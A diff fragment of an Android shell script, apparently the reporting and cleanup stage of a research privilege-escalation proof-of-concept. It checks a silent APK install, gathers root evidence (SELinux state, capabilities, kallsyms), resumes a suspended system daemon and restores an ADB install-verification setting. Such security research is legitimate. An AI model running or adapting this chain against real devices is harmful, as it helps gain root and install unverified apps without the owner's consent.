+HELLO_AFTER_RAW=""
+HELLO_AFTER_RC=127
+HELLO_AFTER_PRESENT=0
+HELLO_AFTER_PATH=""
+HELLO_PKG_LIST=""
+HELLO_AFTER_RAW=$("$T" timeout 3 /system/bin/pm path "$HELLO_PACKAGE" 2>&1)
+HELLO_AFTER_RC=$?
+case "$HELLO_AFTER_RAW" in package:*) HELLO_AFTER_PRESENT=1 ;; esac
+HELLO_AFTER_PATH=$(printf '%s\n' "$HELLO_AFTER_RAW" | "$T" grep '^package:' | "$T" head -n 1)
+HELLO_PKG_LIST=$("$T" timeout 3 /system/bin/pm list packages --user 0 --show-versioncode "$HELLO_PACKAGE" 2>/dev/null | "$T" grep "^package:$HELLO_PACKAGE " | "$T" head -n 1)
+PKG_VERIFIED=0
+case "$HELLO_PKG_LIST" in
+  *"versionCode=$HELLO_VERSION_CODE"*|*"versionCode:$HELLO_VERSION_CODE"*) PKG_VERIFIED=1 ;;
+esac
+if [ "$SUCCESS" -eq 1 ] && { [ "$HELLO_AFTER_PRESENT" -ne 1 ] || [ "$PKG_VERIFIED" -ne 1 ]; }; then
+  SUCCESS=0
+  FAILURE_CODE="hello_install_verify_failed"
+fi
+
+HELLO_INSTALL_PROOF_SHORT=$(printf '%s' "$HELLO_INSTALL_PROOF" | "$T" tail -c 1024 2>/dev/null | "$T" tr -d '\r\n')
+DEX_APP_OUT_SHORT=$(printf '%s' "$DEX_APP_OUT" | "$T" tail -c 700 2>/dev/null | "$T" tr -d '\r\n')
+
+LAUNCH_AT_MS=0
+LAUNCH_S=0
+HELLO_AUTO_OPEN_MS=0
+if [ "$SUCCESS" -eq 1 ]; then
+  # Publish the visible result first, then give the browser a bounded countdown
+  # before Hello replaces it in the foreground. The worker still refuses to
+  # launch until the listener has confirmed that the final body was served.
+  BODY_NOW_S=$(date +%s 2>/dev/null)
+  case "$BODY_NOW_S" in ''|*[!0-9]*) BODY_NOW_S=$START_S ;; esac
+  # mksh arithmetic is 32-bit; keep epoch milliseconds as decimal text.
+  AUTO_OPEN_S=$((AUTO_OPEN_MS / 1000))
+  AUTO_OPEN_REM=$((AUTO_OPEN_MS % 1000))
+  LAUNCH_S=$((BODY_NOW_S + AUTO_OPEN_S))
+  LAUNCH_AT_MS="${LAUNCH_S}$(printf '%03d' "$AUTO_OPEN_REM")"
+  HELLO_AUTO_OPEN_MS=$AUTO_OPEN_MS
+fi
+
+NETWORK_JSON=$(printf '{"collector_base":%s,"dex_curl_rc":%s,"egg_curl_rc":%s,"hello_apk_url":%s,"hello_apk_ua":%s,"hello_apk_sha_expected":%s,"hello_apk_sha_actual":%s,"hello_apk_dl_rc":%s,"hello_apk_sha_match":%s}' \
+  "$(jstr "$BASE")" "$(jnum "$DEX_DL_RC")" "$(jnum "$EGG_DL_RC")" "$(jstr "$HELLO_APK_URL")" \
+  "$(jstr "$HELLO_APK_UA")" "$(jstr "$HELLO_APK_SHA")" "$(jstr "$HELLO_APK_SHA_ACTUAL")" \
+  "$(jnum "$HELLO_APK_DL_RC")" "$(jbool "$HELLO_APK_SHA_MATCH")")
+
+ROOT_PROOF_JSON=$(printf '{"nonce":%s,"collected_uid":%s,"id":%s,"context":%s,"enforce":%s,"cap_eff":%s,"seccomp":%s,"no_new_privs":%s,"uid_status":%s,"proc1_context":%s,"proc_version":%s,"kallsyms_head":%s,"package":%s,"install_attempt":%s,"install_result":%s,"install_rc":%s,"source":%s,"collected_at_ms":%s,"proof_ok":%s,"proof_sha256":%s,"work_path":%s,"app_path":%s}' \
+  "$(jstr "$ROOT_NONCE")" "$(jstr "$ROOT_COLLECTED_UID")" "$(jstr "$ROOT_ID")" \
+  "$(jstr "$ROOT_CONTEXT")" "$(jstr "$ROOT_ENFORCE")" "$(jstr "$ROOT_CAP_EFF")" \
+  "$(jstr "$ROOT_SECCOMP")" "$(jstr "$ROOT_NO_NEW_PRIVS")" "$(jstr "$ROOT_UID_STATUS")" \
+  "$(jstr "$ROOT_PROC1")" \
+  "$(jstr "$ROOT_PROC_VERSION")" "$(jstr "$ROOT_KALLSYMS")" "$(jstr "$ROOT_PACKAGE")" \
+  "$(jstr "$ROOT_INSTALL_ATTEMPT")" "$(jstr "$ROOT_INSTALL_RESULT")" "$(jstr "$ROOT_INSTALL_RC")" \
+  "$(jstr "$ROOT_SOURCE")" "$(jnum "$ROOT_COLLECTED_AT_MS")" "$(jbool "$ROOT_PROOF_LOCAL_OK")" \
+  "$(jstr "$HELLO_ROOT_PROOF_SHA")" "$(jstr "$ROOT_PROOF_FILE")" "$(jstr "$HELLO_ROOT_PROOF_APP")")
+
+HELLO_JSON=$(printf '{"package":%s,"activity":%s,"installed_before":%s,"installed":%s,"pm_path_before":%s,"pm_path":%s,"version_name":%s,"version_code":%s,"install_rc":%s,"sha_match":%s,"launch_scheduled":%s,"auto_open_ms":%s,"launch_at_ms":%s,"after_pm_path_rc":%s,"pkg_list":%s,"winning_attempt":%s,"attempt_summary":%s,"raw_failure":%s,"install_attempts":%s,"install_diagnostics":%s,"root_proof":%s}' \
+  "$(jstr "$HELLO_PACKAGE")" "$(jstr "$HELLO_ACTIVITY")" \
+  "$(jbool "$HELLO_BEFORE_PRESENT")" "$(jbool "$HELLO_INSTALL_DONE")" "$(jstr "$HELLO_BEFORE_PATH")" \
+  "$(jstr "$HELLO_AFTER_PATH")" "$(jstr "$HELLO_VERSION_NAME")" "$(jstr "$HELLO_VERSION_CODE")" \
+  "$(jnum "$HELLO_INSTALL_RC")" "$(jbool "$HELLO_APK_SHA_MATCH")" "$(jbool "$SUCCESS")" \
+  "$(jnum "$HELLO_AUTO_OPEN_MS")" "$(jnum "$LAUNCH_AT_MS")" "$(jnum "$HELLO_AFTER_RC")" "$(jstr "$HELLO_PKG_LIST")" \
+  "$(jstr "$HELLO_WINNING_ATTEMPT")" "$(jstr "$HELLO_ATTEMPT_SUMMARY")" "$(jstr "$HELLO_RAW_FAILURE")" \
+  "$HELLO_INSTALL_ATTEMPTS_JSON" "$HELLO_INSTALL_DIAGNOSTICS_JSON" \
+  "$ROOT_PROOF_JSON")
+
+PRIVILEGE_JSON=$(printf '{"iteration":30,"enforcing_netmonitor":%s,"ns_enforcing":%s,"xui_manager":%s,"xui_operation":%s,"operation_add_result":%s,"window_request_sent":%s,"window_request_id":%s,"window_request_error":%s,"window_poll_attempts":%s,"window_first_seen_ms":%s,"window_result":%s,"hold_enforce_during":%s,"hold_netmonitor_during":%s,"ns_hold":%s,"app_data_uid":%s,"hello_install_requested":%s,"hello_install_done":%s,"hello_apk_dl_rc":%s,"hello_apk_sha_match":%s,"hello_install_rc":%s,"hello_launch_deferred":%s,"hello_root_proof_ok":%s,"hello_root_proof_sha":%s,"hello_winning_attempt":%s,"hello_install_proof":%s,"failure_code":%s,"dex_rc":%s,"dex_output":%s}' \
+  "$(jstr "$NETMONITOR_ENFORCING")" "$(jstr "$NETMONITOR_ENFORCING")" "$(jstr "$XUI_MANAGER")" \
+  "$(jstr "$XUI_OPERATION")" \
+  "$(jnum "$OPERATION_ADD_RESULT")" "$(jstr "$WINDOW_REQUEST_SENT")" "$(jnum "$WINDOW_REQUEST_ID")" \
+  "$(jstr "$WINDOW_REQUEST_ERROR")" "$(jstr "$WINDOW_POLL_ATTEMPTS")" "$(jstr "$WINDOW_FIRST_SEEN_MS")" \
+  "$(jstr "$WINDOW_RESULT")" "$(jstr "$HOLD_ENFORCE_DURING")" "$(jstr "$HOLD_NETMONITOR_DURING")" \
+  "$(jstr "$HOLD_NETMONITOR_DURING")" \
+  "$(jstr "$APP_DATA_UID")" \
+  "$(jstr "$HELLO_INSTALL_REQUESTED")" "$(jstr "$HELLO_INSTALL_DONE")" "$(jnum "$HELLO_APK_DL_RC")" \
+  "$(jstr "$HELLO_APK_SHA_MATCH")" "$(jnum "$HELLO_INSTALL_RC")" "$(jstr "$HELLO_LAUNCH_DEFERRED")" \
+  "$(jbool "$ROOT_PROOF_LOCAL_OK")" "$(jstr "$HELLO_ROOT_PROOF_SHA")" "$(jstr "$HELLO_WINNING_ATTEMPT")" \
+  "$(jstr "$HELLO_INSTALL_PROOF_SHORT")" \
+  "$(jstr "$FAILURE_CODE")" "$(jnum "$DEX_APP_RC")" "$(jstr "$DEX_APP_OUT_SHORT")")
+
+if [ "$SUCCESS" -eq 1 ]; then
+  FAILURE_REASON=""
+  FAILURE_DETAIL=""
+else
+  FAILURE_REASON=$(failure_text "$FAILURE_CODE")
+  if [ -n "$HELLO_RAW_FAILURE" ]; then
+    FAILURE_REASON="Hello 安装失败：$HELLO_RAW_FAILURE"
+  fi
+  FAILURE_DETAIL="阶段代码：$FAILURE_CODE; 原始错误：${HELLO_RAW_FAILURE:-none}"
+  if [ -n "$HELLO_APK_DL_RC" ] || [ -n "$HELLO_INSTALL_RC" ] || [ -n "$HELLO_ROOT_PROOF_OK" ]; then
+    FAILURE_DETAIL="$FAILURE_DETAIL; hello_apk_dl_rc=$HELLO_APK_DL_RC; install_rc=$HELLO_INSTALL_RC; root_proof_ok=$ROOT_PROOF_LOCAL_OK"
+  fi
+fi
+
+SCRIPT_JSON=$(printf '{"version":"30-fast-worker","result_port":%s,"listener_lifetime_s":%s,"state_dir":%s,"writes_files":true,"uses_temp_files":true,"auto_open_ms":%s,"cleanup_rc":0}' \
+  "$(jnum "$PORT")" "$(jnum "$LISTENER_LIFETIME")" "$(jstr "$STATE_DIR")" "$(jnum "$HELLO_AUTO_OPEN_MS")")
+
+WRITE_TESTS_JSON=$(printf '{"state_dir":%s,"work_mkdir_rc":%s}' "$(jstr "$STATE_DIR")" "$(jnum "$APP_TMP_RC")")
+
+BODY=$(printf '{"protocol":"xp5-diag-30","iteration":30,"ok":true,"success":%s,"failure_reason":%s,"failure_code":%s,"failure_detail":%s,"collected_at_ms":%s,"hello_launch_at_ms":%s,"hello_auto_open_ms":%s,"run_token":%s,"state_dir":%s,"execution":%s,"system":%s,"policy":%s,"paths":%s,"tools":%s,"network":%s,"delivery":%s,"privilege30":%s,"hello":%s,"write_tests":%s,"script":%s}' \
+  "$(jbool "$SUCCESS")" "$(jstr "$FAILURE_REASON")" "$(jstr "$FAILURE_CODE")" "$(jstr "$FAILURE_DETAIL")" \
+  "$(jnum "$COLLECTED_MS")" "$(jnum "$LAUNCH_AT_MS")" "$(jnum "$HELLO_AUTO_OPEN_MS")" \
+  "$(jstr "$RUN_TOKEN")" "$(jstr "$STATE_DIR")" "$EXECUTION_JSON" \
+  "$SYSTEM_JSON" "$POLICY_JSON" "$PATHS_JSON" "$TOOLS_JSON" "$NETWORK_JSON" "$DELIVERY_JSON" \
+  "$PRIVILEGE_JSON" "$HELLO_JSON" "$WRITE_TESTS_JSON" "$SCRIPT_JSON")
+
+[ -n "$BODY" ] || BODY=$(printf '{"protocol":"xp5-diag-30","iteration":30,"ok":true,"success":false,"failure_reason":"result_build_failed","failure_code":"result_build_failed","failure_detail":"empty payload","collected_at_ms":%s,"hello_launch_at_ms":0,"hello_auto_open_ms":0,"run_token":%s,"state_dir":%s,"privilege30":{}}' "$(jnum "$COLLECTED_MS")" "$(jstr "$RUN_TOKEN")" "$(jstr "$STATE_DIR")")
+
+RESULT_PUBLISHED=1
+if write_body_all "$BODY"; then
+  set_progress result_ready
+else
+  set_progress "failure|body_write_failed|result body could not be written to app data or Download"
+fi
+
+SERVED_OK=0
+if wait_served >/dev/null 2>&1; then
+  SERVED_OK=1
+  # Let the browser finish reading and closing the response before the parent
+  # listener is torn down. This mirrors the user-build-proven I21/I25 timing.
+  "$T" sleep 1 2>/dev/null || true
+fi
+kill_listener
+
+LAUNCH_PROOF=""
+RESTORE_STATE="not_checked"
+CONT_PROOF=""
+CONT_RC=""
+LAUNCH_RC=""
+ENFORCE_AFTER_CONT=""
+HELLO_FOREGROUND=0
+RESUMED_ACTIVITY=""
+if [ "$SUCCESS" -eq 1 ]; then
+  if [ "$SERVED_OK" -eq 1 ]; then
+    SERVED_AT_S=$(date +%s 2>/dev/null)
+    case "$SERVED_AT_S" in ''|*[!0-9]*) SERVED_AT_S=$START_S ;; esac
+    TARGET_S=$LAUNCH_S
+    # Requirement: the cached result page renders before foregrounding Hello.
+    # Preserve at least five seconds in case the fetch happened late.
+    MIN_S=$((SERVED_AT_S + 5))
+    [ "$MIN_S" -gt "$TARGET_S" ] && TARGET_S=$MIN_S
+    NOW_S=$(date +%s 2>/dev/null)
+    case "$NOW_S" in ''|*[!0-9]*) NOW_S=$START_S ;; esac
+    while [ "$NOW_S" -lt "$TARGET_S" ]; do
+      "$T" sleep 0.2
+      NOW_S=$(date +%s 2>/dev/null)
+      case "$NOW_S" in ''|*[!0-9]*) NOW_S=$TARGET_S ;; esac
+    done
+    printf '1\n' > "$WORK/go" 2>/dev/null
+  else
+    printf '0\n' > "$WORK/go" 2>/dev/null
+  fi
+  N=0
+  while [ ! -f "$WORK/launch.txt" ] \
+      || ! "$T" grep -q 'LAUNCH_DONE' "$WORK/launch.txt" 2>/dev/null \
+      || ! "$T" grep -q 'cont_rc=' "$WORK/launch.txt" 2>/dev/null; do
+    [ "$N" -ge 180 ] && break
+    "$T" sleep 0.1
+    N=$((N + 1))
+  done
+  LAUNCH_PROOF=$("$T" cat "$WORK/launch.txt" 2>/dev/null)
+  text_value() {
+    printf '%s\n' "$1" | "$T" grep "^$2=" 2>/dev/null | "$T" tail -n 1 | "$T" cut -d= -f2-
+  }
+  LAUNCH_RC=$(text_value "$LAUNCH_PROOF" launch_rc)
+  CONT_PROOF=$(text_value "$LAUNCH_PROOF" cont_rc)
+  CONT_RC=${CONT_PROOF%% *}
+  ENFORCE_AFTER_CONT=$(text_value "$LAUNCH_PROOF" enforce_after_cont | "$T" tr -d ' \r\n')
+  RESUMED_ACTIVITY=$(text_value "$LAUNCH_PROOF" resumed | "$T" tr -d '\r\n')
+  case "$LAUNCH_RC" in
+    0)
+      case "$RESUMED_ACTIVITY" in
+        *com.xp.securityhello30*) HELLO_FOREGROUND=1 ;;
+      esac
+      ;;
+  esac
+  case "$ENFORCE_AFTER_CONT" in
+    1) RESTORE_STATE="enforcing_restored" ;;
+    0) RESTORE_STATE="permissive" ;;
+    *)
+      if [ "$CONT_RC" = "0" ]; then
+        RESTORE_STATE="sigcont_sent"
+      else
+        RESTORE_STATE="not_verified"
+      fi
+      ;;
+  esac
+else
+  if [ -f "$WORK/d" ] && [ ! -f "$WORK/go" ]; then
+    printf '0\n' > "$WORK/go" 2>/dev/null
+  fi
+  XP=$(pidof xpaftersalesd 2>/dev/null)
+  if [ -n "$XP" ]; then
+    kill -CONT $XP 2>/dev/null
+    RESTORE_STATE="sigcont_sent"
+  else
+    RESTORE_STATE="not_applicable"
+  fi
+fi
+
+CLEANUP_OUT=""
+CLEANUP_RC=127
+if [ -f "$WORK/d" ]; then
+  CLEANUP_OUT=$("$T" timeout 10 /system/bin/app_process -Djava.class.path="$WORK/d" /system/bin DexProbe30 cleanup "$EGG_ID" 2>&1)
+  CLEANUP_RC=$?
+fi
+
+VV_POST_EXACT=$(read_vv)
+VV_POST_RC=$?
+VV_POST_ERR=""
+if [ "$VV_POST_EXACT" = "READ_ERROR_VALUE" ]; then
+  VV_POST_ERR=$(/system/bin/settings get global verifier_verify_adb_installs 2>&1 | "$T" head -n 2 | "$T" tr '\n' ' ')
+fi
+VV_RESTORE_ATTEMPTED=0
+VV_RESTORE_RC=0
+if [ "$VV_PRE_RC" -eq 0 ] && [ "$VV_POST_RC" -eq 0 ] \
+    && [ "$VV_PRE_EXACT" != "READ_ERROR_VALUE" ] && [ "$VV_POST_EXACT" != "READ_ERROR_VALUE" ] \
+    && [ "$VV_POST_EXACT" != "$VV_PRE_EXACT" ]; then
+  VV_RESTORE_ATTEMPTED=1
+  if [ "$VV_PRE_EXACT" = "UNSET_VALUE" ]; then
+    VV_RESTORE_OUT=$(/system/bin/settings delete global verifier_verify_adb_installs 2>&1)
+  else
+    VV_RESTORE_OUT=$(/system/bin/settings put global verifier_verify_adb_installs "$VV_PRE_EXACT" 2>&1)
+  fi
+  VV_RESTORE_RC=$?
+  VV_POST_EXACT=$(read_vv)
+  VV_POST_RC=$?
+  if [ "$VV_POST_EXACT" = "READ_ERROR_VALUE" ]; then
+    VV_POST_ERR=$(/system/bin/settings get global verifier_verify_adb_installs 2>&1 | "$T" head -n 2 | "$T" tr '\n' ' ')
+  fi
+else
+  VV_RESTORE_OUT=""
+fi
+VV_POST_OK=0
+[ "$VV_PRE_RC" -eq 0 ] && [ "$VV_POST_RC" -eq 0 ] \
+  && [ "$VV_PRE_EXACT" != "READ_ERROR_VALUE" ] && [ "$VV_POST_EXACT" != "READ_ERROR_VALUE" ] \
+  && [ "$VV_POST_EXACT" = "$VV_PRE_EXACT" ] && VV_POST_OK=1
+
+FINISH_S=$(date +%s 2>/dev/null)
+case "$FINISH_S" in ''|*[!0-9]*) FINISH_S=$START_S ;; esac
+if [ "$FINISH_S" -gt 0 ]; then
+  FINISH_MS="${FINISH_S}000"
+else
+  FINISH_MS=0
+fi
+POST_JSON=$(printf '{"success":%s,"failure_code":%s,"launch_at_ms":%s,"launch_rc":%s,"launch_proof":%s,"hello_foreground":%s,"resumed":%s,"restore_state":%s,"cont_rc":%s,"enforce_after_cont":%s,"cleanup_rc":%s,"cleanup_output":%s,"served":%s,"finished_at_ms":%s,"state_dir":%s,"run_token":%s,"verifier_verify_pre":%s,"verifier_verify_post":%s,"verifier_pre_rc":%s,"verifier_post_rc":%s,"verifier_pre_error":%s,"verifier_post_error":%s,"verifier_post_ok":%s,"verifier_restore_attempted":%s,"verifier_restore_rc":%s,"verifier_restore_output":%s}' \
+  "$(jbool "$SUCCESS")" "$(jstr "$FAILURE_CODE")" "$(jnum "$LAUNCH_AT_MS")" "$(jnum "$LAUNCH_RC")" "$(jstr "$LAUNCH_PROOF")" \
+  "$(jbool "$HELLO_FOREGROUND")" "$(jstr "$RESUMED_ACTIVITY")" \
+  "$(jstr "$RESTORE_STATE")" "$(jstr "$CONT_RC")" "$(jstr "$ENFORCE_AFTER_CONT")" "$(jnum "$CLEANUP_RC")" "$(jstr "$CLEANUP_OUT")" \
+  "$(jbool "$SERVED_OK")" "$(jnum "$FINISH_MS")" "$(jstr "$STATE_DIR")" "$(jstr "$RUN_TOKEN")" \
+  "$(jstr "$VV_PRE_EXACT")" "$(jstr "$VV_POST_EXACT")" "$(jnum "$VV_PRE_RC")" "$(jnum "$VV_POST_RC")" "$(jstr "$VV_PRE_ERR")" "$(jstr "$VV_POST_ERR")" "$(jbool "$VV_POST_OK")" "$(jbool "$VV_RESTORE_ATTEMPTED")" \
+  "$(jnum "$VV_RESTORE_RC")" "$(jstr "$VV_RESTORE_OUT")")
+for D in "$APP" "$SD"; do
+  printf '%s' "$POST_JSON" > "$D/.q30_post.json" 2>/dev/null || true
+done
+
+# Give the page and the bench harness a bounded window to capture the exact
+# result and post-launch evidence, then remove all run files.
+"$T" sleep 5 2>/dev/null || true
+cleanup_run_files
+trap - EXIT
+exit 0
